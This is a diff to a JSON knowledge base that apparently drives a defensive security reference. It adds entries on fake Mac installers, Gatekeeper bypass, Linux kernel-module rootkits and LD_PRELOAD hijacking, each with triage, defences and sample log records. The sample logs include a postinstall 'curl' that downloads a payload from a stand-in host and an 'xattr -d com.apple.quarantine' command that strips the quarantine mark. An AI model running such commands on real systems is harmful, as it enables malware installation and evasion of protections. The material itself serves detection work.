@@ -6063,7 +6063,7 @@
                 }
               ]
             },
-            "then": "It appears only if you asked for it, with a rule such as \"-w /etc/cron.d -p wa -k cron\"."
+            "then": "It appears only if you asked for it, with a rule such as \"-a always,exit -F arch=b64 -F dir=/etc/cron.d -F perm=wa -F key=cron\"."
           },
           {
             "from": 1,
@@ -10018,6 +10018,293 @@
       }
     },
     {
+      "id": "attack-fake-mac-installers",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Fake Mac installers",
+      "aliases": [
+        "malicious dmg",
+        "malicious pkg",
+        "trojanized Mac app",
+        "postinstall script",
+        "fake Mac app",
+        "malvertising",
+        "notarized malware"
+      ],
+      "keywords": [
+        "fake mac installers",
+        "endpoint and persistence",
+        "malicious dmg",
+        "malicious pkg",
+        "trojanized mac app",
+        "postinstall script",
+        "fake mac app",
+        "malvertising",
+        "notarized malware",
+        "macsync",
+        "odyssey",
+        "applejeus"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Somebody searches for a meeting app and clicks the first result, which is an advert. The page looks right and the download looks right. The app inside is the attacker's, or a real one with something added.",
+      "commonImplementations": [
+        "MacSync",
+        "Odyssey",
+        "AppleJeus"
+      ],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1204.002",
+          "T1546.016"
+        ],
+        "paths": [
+          "/var/log/install.log",
+          "pkgutil --pkgs",
+          "pkgutil --check-signature Meeting.pkg"
+        ],
+        "implementations": [
+          "Odyssey",
+          "AppleJeus"
+        ]
+      },
+      "shard": "attacks",
+      "significance": "An installer package may carry a script, and with the owner's password that script runs as root. It is the shortest way there is from a web page to full control of a Mac.",
+      "triage": [
+        "Ask where the file came from, and compare that address with the maker's real one, letter by letter.",
+        "Read the package's signature with pkgutil. The name should be the maker's, and not a person that nobody has heard of.",
+        "Look at what was added to LaunchDaemons, LaunchAgents and the login items in the ten minutes after."
+      ],
+      "caveats": "Office, printer drivers and VPN programs come as packages, ask for the password and run scripts too. Theirs are signed by the company whose name is on the box, and the same package is on many of your Macs.",
+      "stop": [
+        "Offer the apps that people need in one place, such as the App Store or your company's own portal. Then nobody has to search for them.",
+        "Do not take Apple's check as proof. In 2025, Jamf found a stealer that was signed and had been through it. Apple cancelled the certificate later.",
+        "If one was installed, treat the Mac as lost. Take it off the network, change passwords from another device, and set it up again."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker's web page",
+            "what": "copies a real one",
+            "icon": "<path d=\"M7 18a5 5 0 0 1-.6-9.96A6 6 0 0 1 18 9a4.5 4.5 0 0 1-.5 9z\"/>"
+          },
+          {
+            "name": "Mac",
+            "what": "installs what it is given",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Mac's owner",
+            "what": "wants a meeting app",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Hand over a disk image",
+            "text": "The owner downloads a .dmg file and opens it. It appears on the desktop as if it were a disk.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, MOUNT",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "f_mntonname",
+                  "value": "/Volumes/Meeting Setup",
+                  "why": "The name of the disk. Search the other Macs for it."
+                },
+                {
+                  "name": "f_fstypename",
+                  "value": "apfs"
+                }
+              ]
+            },
+            "then": "The page it came from is in the browser's history."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Type the password",
+            "text": "The package asks for an administrator, as many good ones do.",
+            "quiet": "This window is Apple's own, and the question is real. What the password is used for is the trouble."
+          },
+          {
+            "from": 1,
+            "to": 1,
+            "label": "Run the script inside",
+            "text": "Before or after the files are copied, the installer runs a script from the package, as root.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/System/Library/PrivateFrameworks/PackageKit.framework/Versions/A/XPCServices/package_script_service.xpc/Contents/MacOS/package_script_service",
+                  "why": "The part of the installer that runs scripts."
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/bin/bash"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "/bin/bash /tmp/PKInstallSandbox.k1Xq9a/Scripts/com.meeting.setup.pV3s/postinstall ...",
+                  "why": "Runs once everything else is in place."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 0,
+            "label": "Fetch the rest",
+            "text": "The package holds almost nothing bad. The script brings in the real program, so a scan of the download finds little.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/bash"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/curl",
+                  "why": "An installer should already have what it needs."
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "curl -fsSL https://cdn.example/u -o /Library/Application Support/.upd"
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "What the installer did",
+            "value": "/var/log/install.log",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "Each package with its time."
+          },
+          {
+            "label": "Packages that were installed",
+            "value": "pkgutil --pkgs",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Add --pkg-info and a name to see when."
+          },
+          {
+            "label": "Who signed it",
+            "value": "pkgutil --check-signature Meeting.pkg",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Works on the file, before you open it."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-gatekeeper-bypass",
+            "title": "Getting past Gatekeeper"
+          },
+          {
+            "id": "attack-mac-password-stealers",
+            "title": "Mac password stealers"
+          },
+          {
+            "id": "attack-mac-login-item-persistence",
+            "title": "Mac login item persistence"
+          },
+          {
+            "id": "attack-supply-chain-compromise",
+            "title": "Supply-chain compromise"
+          },
+          {
+            "id": "attack-drive-by-download",
+            "title": "Drive-by download"
+          }
+        ]
+      },
+      "related": [
+        "attack-gatekeeper-bypass",
+        "attack-mac-password-stealers",
+        "attack-mac-login-item-persistence",
+        "attack-supply-chain-compromise",
+        "attack-drive-by-download"
+      ],
+      "attack": [
+        {
+          "id": "T1204.002",
+          "name": "User Execution: Malicious File",
+          "url": "https://attack.mitre.org/techniques/T1204/002/"
+        },
+        {
+          "id": "T1546.016",
+          "name": "Event Triggered Execution: Installer Packages",
+          "url": "https://attack.mitre.org/techniques/T1546/016/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Apple, the three layers against malware",
+          "url": "https://support.apple.com/guide/security/protecting-against-malware-sec469d47bd8/web"
+        },
+        {
+          "label": "Apple, opening apps safely",
+          "url": "https://support.apple.com/en-us/102445"
+        },
+        {
+          "label": "Jamf, a stealer that Apple had checked",
+          "url": "https://www.jamf.com/blog/macsync-stealer-evolution-code-signed-swift-malware-analysis/"
+        },
+        {
+          "label": "Apple, the event for a mounted disk",
+          "url": "https://developer.apple.com/documentation/endpointsecurity/es_event_mount_t"
+        },
+        {
+          "label": "Elastic, a rule for installers that call out",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/macos/execution_installer_package_spawned_network_event.toml"
+        },
+        {
+          "label": "The installer command, and where it logs",
+          "url": "https://keith.github.io/xcode-man-pages/installer.8.html"
+        },
+        {
+          "label": "The pkgutil command",
+          "url": "https://keith.github.io/xcode-man-pages/pkgutil.1.html"
+        },
+        {
+          "label": "MITRE ATT&CK, Installer Packages",
+          "url": "https://attack.mitre.org/techniques/T1546/016/"
+        },
+        {
+          "label": "MITRE ATT&CK, Malicious File",
+          "url": "https://attack.mitre.org/techniques/T1204/002/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-file-inclusion",
       "kind": "attack",
       "section": "attacks",
@@ -10254,6 +10541,272 @@
           }
         ]
       }
+    },
+    {
+      "id": "attack-gatekeeper-bypass",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Getting past Gatekeeper",
+      "aliases": [
+        "Gatekeeper bypass",
+        "com.apple.quarantine",
+        "quarantine flag",
+        "xattr",
+        "spctl",
+        "Open Anyway",
+        "notarization",
+        "unsigned Mac app"
+      ],
+      "keywords": [
+        "getting past gatekeeper",
+        "endpoint and persistence",
+        "gatekeeper bypass",
+        "com.apple.quarantine",
+        "quarantine flag",
+        "xattr",
+        "spctl",
+        "open anyway",
+        "notarization",
+        "unsigned mac app"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "When you download an app, the browser puts a small mark on it. The first time you open it, a part of macOS called Gatekeeper sees the mark and asks two things: is the maker known, and has Apple checked this? If not, the app will not open.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1553.001"
+        ],
+        "paths": [
+          "spctl --status",
+          "spctl --assess -vv \"/Applications/Name.app\"",
+          "sudo eslogger gatekeeper_user_override"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "So attackers work on the person and not on the lock. A web page that says \"the warning is normal, do this\" is usually enough. Without the mark, the question about an unknown maker may never be asked.",
+      "triage": [
+        "Find where the app came from. The browser's history shows the page, and the mark shows which program fetched it.",
+        "Look at the maker's name with \"codesign -dv --verbose=4\". An app with no name, or one that does not fit, should go.",
+        "See whether the same app was allowed on other Macs. If several people did it on one day, they were all sent the same page."
+      ],
+      "caveats": "Developers and people who use Homebrew remove the mark now and then, and small free apps often have no known maker. It should be the same few people. Somebody in accounts who does it for the first time has probably been talked into it.",
+      "stop": [
+        "Set Gatekeeper through device management, so that people cannot loosen it. Then try an unsigned app yourself, to see what they are still offered.",
+        "Tell people that a page which explains how to get past a warning is itself the warning.",
+        "Keep macOS up to date. Holes such as Achilles (CVE-2022-42821) let an app through with no question at all, until they were mended."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker's web page",
+            "what": "offers the app",
+            "icon": "<path d=\"M7 18a5 5 0 0 1-.6-9.96A6 6 0 0 1 18 9a4.5 4.5 0 0 1-.5 9z\"/>"
+          },
+          {
+            "name": "Mac",
+            "what": "runs Gatekeeper",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Mac's owner",
+            "what": "wants the app",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Send the app",
+            "text": "The browser saves it and adds the mark.",
+            "log": {
+              "at": 1,
+              "record": "The mark on the file",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "com.apple.quarantine",
+                  "value": "0083;6b322858;Safari;5C1E7A40-...",
+                  "why": "Flags, the time, the program that fetched it, and a number."
+                }
+              ]
+            },
+            "then": "It is kept with the file. Read it with \"xattr -p com.apple.quarantine\" and the file's name."
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "\"Not opened\"",
+            "text": "Gatekeeper finds no known maker, and stops the app.",
+            "quiet": "This is the protection doing its work. The danger is in what the owner does next."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Press \"Open Anyway\"",
+            "text": "The page has a picture that shows where to click: System Settings, then Privacy & Security. Since macOS 15, a Control-click on the app is no longer enough.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, GATEKEEPER_USER_OVERRIDE",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "file",
+                  "value": "/Users/jo/Downloads/Meeting Setup.app",
+                  "why": "Opened by hand, against the warning."
+                },
+                {
+                  "name": "signing_info",
+                  "value": "(none)",
+                  "why": "Nobody has put their name to it."
+                }
+              ]
+            },
+            "then": "Every one of these deserves a look. There should be few."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Or paste a line that removes the mark",
+            "text": "Some pages ask for this instead. Afterwards there is nothing for Gatekeeper to see.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/xattr"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "xattr -d com.apple.quarantine /Users/jo/Downloads/Meeting Setup.app",
+                  "why": "\"-d\" is delete."
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Or never have the mark at all",
+            "text": "A file fetched with curl, or copied from a USB stick, may not get one.",
+            "quiet": "No mark, so no question and no override record. Look for curl saving a file that is then started."
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "Is it on?",
+            "value": "spctl --status",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "It should say \"assessments enabled\"."
+          },
+          {
+            "label": "What would Gatekeeper say?",
+            "value": "spctl --assess -vv \"/Applications/Name.app\"",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Shows whether it is accepted, and who made it."
+          },
+          {
+            "label": "Overrides as they happen",
+            "value": "sudo eslogger gatekeeper_user_override",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Only while it runs. \"eslogger --list-events\" shows whether your version has it."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-fake-mac-installers",
+            "title": "Fake Mac installers"
+          },
+          {
+            "id": "attack-mac-password-stealers",
+            "title": "Mac password stealers"
+          },
+          {
+            "id": "attack-drive-by-download",
+            "title": "Drive-by download"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-code-signing-certificates-and-private-keys",
+            "title": "Code-signing certificates and private keys"
+          }
+        ]
+      },
+      "related": [
+        "attack-fake-mac-installers",
+        "attack-mac-password-stealers",
+        "attack-drive-by-download",
+        "artefact-code-signing-certificates-and-private-keys"
+      ],
+      "attack": [
+        {
+          "id": "T1553.001",
+          "name": "Subvert Trust Controls: Gatekeeper Bypass",
+          "url": "https://attack.mitre.org/techniques/T1553/001/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Apple, Gatekeeper",
+          "url": "https://support.apple.com/guide/security/gatekeeper-and-runtime-protection-sec5599b66df/web"
+        },
+        {
+          "label": "Apple, opening an app from an unknown developer",
+          "url": "https://support.apple.com/guide/mac-help/mh40616/mac"
+        },
+        {
+          "label": "Apple, the change in macOS Sequoia",
+          "url": "https://developer.apple.com/news/?id=saqachfa"
+        },
+        {
+          "label": "Apple, the override event",
+          "url": "https://developer.apple.com/documentation/endpointsecurity/es_event_gatekeeper_user_override_t"
+        },
+        {
+          "label": "Microsoft, the Achilles hole and the quarantine mark",
+          "url": "https://www.microsoft.com/en-us/security/blog/2022/12/19/gatekeepers-achilles-heel-unearthing-a-macos-vulnerability/"
+        },
+        {
+          "label": "Apple, the setting that stops overrides",
+          "url": "https://developer.apple.com/documentation/devicemanagement/systempolicymanaged"
+        },
+        {
+          "label": "The spctl command",
+          "url": "https://keith.github.io/xcode-man-pages/spctl.8.html"
+        },
+        {
+          "label": "MITRE ATT&CK, Gatekeeper Bypass",
+          "url": "https://attack.mitre.org/techniques/T1553/001/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
     },
     {
       "id": "attack-golden-saml",
@@ -13472,6 +14025,283 @@
       }
     },
     {
+      "id": "attack-kernel-module-rootkit",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Hidden kernel modules (rootkits)",
+      "aliases": [
+        "Linux rootkit",
+        "LKM rootkit",
+        "loadable kernel module",
+        "insmod",
+        "modprobe",
+        "tainted kernel",
+        "out-of-tree module"
+      ],
+      "keywords": [
+        "hidden kernel modules (rootkits)",
+        "endpoint and persistence",
+        "linux rootkit",
+        "lkm rootkit",
+        "loadable kernel module",
+        "insmod",
+        "modprobe",
+        "tainted kernel",
+        "out-of-tree module",
+        "reptile",
+        "drovorub"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "The kernel is the heart of Linux. Every program asks it which files, programs and connections there are. A module is a piece that can be added while it runs, usually so that new hardware works. This attack adds one that lies.",
+      "commonImplementations": [
+        "Reptile",
+        "Drovorub"
+      ],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1014",
+          "T1547.006"
+        ],
+        "paths": [
+          "journalctl -k --grep \"taint\"",
+          "/etc/modules-load.d/ and /etc/modules",
+          "ausearch -k module-load -i"
+        ],
+        "implementations": [
+          "Reptile",
+          "Drovorub"
+        ]
+      },
+      "shard": "attacks",
+      "significance": "From then on, the server's own tools cannot be trusted. A program can be running, sending data and using half of the processor while every command says that all is well. Drovorub and Reptile both work this way.",
+      "triage": [
+        "Compare the kernel's log with lsmod. One that was loaded, never removed and is not in the list is probably hiding.",
+        "Read /proc/sys/kernel/tainted. 0 is clean. If 4096 is part of the number, a module was built elsewhere, and 8192 means one was not signed.",
+        "Compare the inside with the outside: the firewall's list of connections with the server's own."
+      ],
+      "caveats": "Graphics drivers, VirtualBox, ZFS and some security products are built outside the kernel, and taint it on every start. The same names appear on each server that has them. Look up the ones on yours, and treat a new name as news.",
+      "stop": [
+        "Make the kernel refuse a module without a good signature, with module.sig_enforce=1 or kernel lockdown. Then test it, as Secure Boot alone may not turn this on.",
+        "On a server whose hardware never changes, set kernel.modules_disabled to 1 after it starts. Nothing more can be loaded until the next restart.",
+        "Do not try to clean it. Copy the disk from another computer, then build the server again."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "already has root",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "Kernel",
+            "what": "answers every program",
+            "icon": "<circle cx=\"12\" cy=\"12\" r=\"2.6\"/><circle cx=\"12\" cy=\"12\" r=\"6.4\"/><path d=\"M12 2.6v3M12 18.4v3M2.6 12h3M18.4 12h3M5.4 5.4l2.1 2.1M16.5 16.5l2.1 2.1M18.6 5.4l-2.1 2.1M7.5 16.5l-2.1 2.1\"/>"
+          },
+          {
+            "name": "Admin",
+            "what": "asks what is running",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Firewall",
+            "what": "sees the traffic",
+            "icon": "<rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"1\"/><path d=\"M3 9.3h18M3 14.7h18M9 4v5.3M15 9.3v5.4M9 14.7V20\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Load the module",
+            "text": "The kernel notes that this one was built somewhere else, and that nobody signed it.",
+            "log": {
+              "at": 1,
+              "record": "systemd journal",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "SYSLOG_IDENTIFIER",
+                  "value": "kernel"
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "netfltr: loading out-of-tree module taints kernel.",
+                  "why": "\"Tainted\" is the kernel's word for \"I can no longer vouch for myself\"."
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "netfltr: module verification failed: signature and/or required key missing - tainting kernel",
+                  "why": "The name at the front is the module's."
+                }
+              ]
+            },
+            "then": "With the audit rules for modules, the audit log also says which program loaded it and for whom, beside a KERN_MODULE record."
+          },
+          {
+            "from": 1,
+            "to": 1,
+            "label": "Take itself off the list",
+            "text": "The module removes its own name from the list that lsmod reads.",
+            "quiet": "Hiding makes no record. The two lines from step 1 are already written, so send them to another computer before they can be cut out."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "\"What is running?\"",
+            "text": "The administrator uses ps, ls and ss. Each one asks the kernel, and the module takes some lines out of the answer.",
+            "quiet": "The answer looks complete, and that is the danger. No tool reports an error."
+          },
+          {
+            "from": 1,
+            "to": 3,
+            "label": "Call out",
+            "text": "The hidden program connects to its owner. The firewall is a different computer, so the module cannot make it lie.",
+            "log": {
+              "at": 3,
+              "record": "Firewall log, a connection allowed",
+              "phrase": "on the firewall",
+              "fields": [
+                {
+                  "name": "src",
+                  "value": "10.0.4.21"
+                },
+                {
+                  "name": "dst",
+                  "value": "203.0.113.80"
+                },
+                {
+                  "name": "dpt",
+                  "value": "443"
+                },
+                {
+                  "name": "out",
+                  "value": "48210233",
+                  "why": "48 MB left the server. Ask the server with ss, and it says there is no such connection."
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "What the kernel said",
+            "value": "journalctl -k --grep \"taint\"",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Ask the copy on your log server too."
+          },
+          {
+            "label": "Modules that load at the start",
+            "value": "/etc/modules-load.d/ and /etc/modules",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "How it comes back after a restart."
+          },
+          {
+            "label": "Who loaded it",
+            "value": "ausearch -k module-load -i",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Needs the audit rules for modules."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-bootkit",
+            "title": "Bootkit"
+          },
+          {
+            "id": "attack-ld-preload-library-hijacking",
+            "title": "LD_PRELOAD library hijacking"
+          },
+          {
+            "id": "attack-linux-log-tampering",
+            "title": "Linux log tampering"
+          }
+        ],
+        "learn": [
+          {
+            "id": "ref-linux-linux-process-utilities-ps-top-and-lsof",
+            "title": "Linux process utilities: ps, top and lsof"
+          },
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          }
+        ]
+      },
+      "related": [
+        "attack-bootkit",
+        "attack-ld-preload-library-hijacking",
+        "attack-linux-log-tampering",
+        "ref-linux-linux-process-utilities-ps-top-and-lsof",
+        "ref-linux-auditd-and-linux-auditing"
+      ],
+      "attack": [
+        {
+          "id": "T1014",
+          "name": "Rootkit",
+          "url": "https://attack.mitre.org/techniques/T1014/"
+        },
+        {
+          "id": "T1547.006",
+          "name": "Boot or Logon Autostart Execution: Kernel Modules and Extensions",
+          "url": "https://attack.mitre.org/techniques/T1547/006/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Linux kernel, tainted kernels",
+          "url": "https://docs.kernel.org/admin-guide/tainted-kernels.html"
+        },
+        {
+          "label": "Linux kernel, signed modules",
+          "url": "https://docs.kernel.org/admin-guide/module-signing.html"
+        },
+        {
+          "label": "Linux kernel, turning module loading off",
+          "url": "https://docs.kernel.org/admin-guide/sysctl/kernel.html"
+        },
+        {
+          "label": "Linux manual, kernel lockdown",
+          "url": "https://man7.org/linux/man-pages/man7/kernel_lockdown.7.html"
+        },
+        {
+          "label": "Linux audit, rules for modules",
+          "url": "https://github.com/linux-audit/audit-userspace/blob/master/rules/43-module-load.rules"
+        },
+        {
+          "label": "Elastic, catching Linux rootkits",
+          "url": "https://www.elastic.co/security-labs/linux-rootkits-2-caught-in-the-act"
+        },
+        {
+          "label": "MITRE ATT&CK, Rootkit",
+          "url": "https://attack.mitre.org/techniques/T1014/"
+        },
+        {
+          "label": "MITRE ATT&CK, Kernel Modules and Extensions",
+          "url": "https://attack.mitre.org/techniques/T1547/006/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-kubernetes-admission-controller-and-webhook-abuse",
       "kind": "attack",
       "section": "attacks",
@@ -14649,6 +15479,559 @@
       }
     },
     {
+      "id": "attack-ld-preload-library-hijacking",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "LD_PRELOAD library hijacking",
+      "aliases": [
+        "ld.so.preload",
+        "LD_PRELOAD rootkit",
+        "dynamic linker hijacking",
+        "userland rootkit",
+        "shared object",
+        ".so file"
+      ],
+      "keywords": [
+        "ld_preload library hijacking",
+        "endpoint and persistence",
+        "ld.so.preload",
+        "ld_preload rootkit",
+        "dynamic linker hijacking",
+        "userland rootkit",
+        "shared object",
+        ".so file",
+        "perfctl",
+        "symbiote"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Linux programs share common code, kept in files called libraries. One setting can say \"load this library first, before all the others\". The attacker uses it to put their own library in front.",
+      "commonImplementations": [
+        "perfctl",
+        "Symbiote"
+      ],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1574.006"
+        ],
+        "paths": [
+          "/etc/ld.so.preload",
+          "/proc/<number>/maps",
+          "grep -r LD_PRELOAD /etc/systemd /etc/environment"
+        ],
+        "implementations": [
+          "perfctl",
+          "Symbiote"
+        ]
+      },
+      "shard": "attacks",
+      "significance": "Their code then runs inside ordinary programs. It can take lines out of what ls and ps show, or read a password as it is typed. perfctl hides a crypto miner this way.",
+      "triage": [
+        "See whether /etc/ld.so.preload exists, with a static tool or by reading the disk from another computer. The library may hide it from the usual ones.",
+        "Look for LD_PRELOAD in the settings of services, and in what running programs were given (/proc/<number>/environ).",
+        "Read the memory map of sshd. Each library it has loaded is listed there with its path."
+      ],
+      "caveats": "Some monitoring agents, and Wine, load a library this way. They belong to a product that you can point to, and most name it for one program only. A file that does it for the whole server should have an owner who can say why.",
+      "stop": [
+        "Watch the preload file on every server, and treat a change as urgent.",
+        "When you find one, assume that every password typed since then is known. Change them from somewhere else.",
+        "Rebuild the server. Removing the file ends the hiding, but not whatever was being hidden."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "already has root",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "Linux server",
+            "what": "loads the library for all",
+            "icon": "<rect x=\"4\" y=\"3\" width=\"16\" height=\"8\" rx=\"1\"/><rect x=\"4\" y=\"13\" width=\"16\" height=\"8\" rx=\"1\"/><path d=\"M8 7h.01M8 17h.01\"/>"
+          },
+          {
+            "name": "Administrator",
+            "what": "looks for the trouble",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Copy a library in",
+            "text": "It is one small file, with a name much like the ones around it.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a watched file",
+              "fields": [
+                {
+                  "name": "name",
+                  "value": "/usr/local/lib/libsysnet.so"
+                },
+                {
+                  "name": "nametype",
+                  "value": "CREATE"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/cp",
+                  "why": "A real library arrives in a package."
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Name it in the preload file",
+            "text": "From this moment, every program that starts on the server loads it.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a watched file",
+              "fields": [
+                {
+                  "name": "name",
+                  "value": "/etc/ld.so.preload",
+                  "why": "Most servers do not have this file at all."
+                },
+                {
+                  "name": "nametype",
+                  "value": "CREATE"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash"
+                },
+                {
+                  "name": "key",
+                  "value": "preload"
+                }
+              ]
+            },
+            "then": "Ask for it with the rule \"-a always,exit -F arch=b64 -F path=/etc/ld.so.preload -F perm=wa -F key=preload\". It hardly ever goes off, so look at once when it does."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "\"Why is it so slow?\"",
+            "text": "Every tool the administrator starts loads the library first. It removes the miner from the list, and removes itself.",
+            "quiet": "Nothing goes wrong, so nothing is recorded. perfctl even stops mining when somebody signs in."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Ask a program that shares nothing",
+            "text": "A few tools carry all their own code and load no libraries. They tell the truth.",
+            "log": {
+              "at": 1,
+              "record": "busybox ps, beside the usual ps",
+              "fields": [
+                {
+                  "name": "ps",
+                  "value": "212 programs"
+                },
+                {
+                  "name": "busybox ps",
+                  "value": "214 programs",
+                  "why": "Two are being hidden. Find out which."
+                }
+              ]
+            },
+            "then": "Bring your own busybox, built to stand alone (\"static\"). The copy on the server may not be."
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "The preload file",
+            "value": "/etc/ld.so.preload",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Often missing, and that is good."
+          },
+          {
+            "label": "What a program has loaded",
+            "value": "/proc/<number>/maps",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Start with the number of sshd."
+          },
+          {
+            "label": "Set for one service",
+            "value": "grep -r LD_PRELOAD /etc/systemd /etc/environment",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Look in the startup files of the shell too."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-dll-search-order-hijacking-and-side-loading",
+            "title": "DLL search-order hijacking and side-loading"
+          },
+          {
+            "id": "attack-kernel-module-rootkit",
+            "title": "Hidden kernel modules (rootkits)"
+          },
+          {
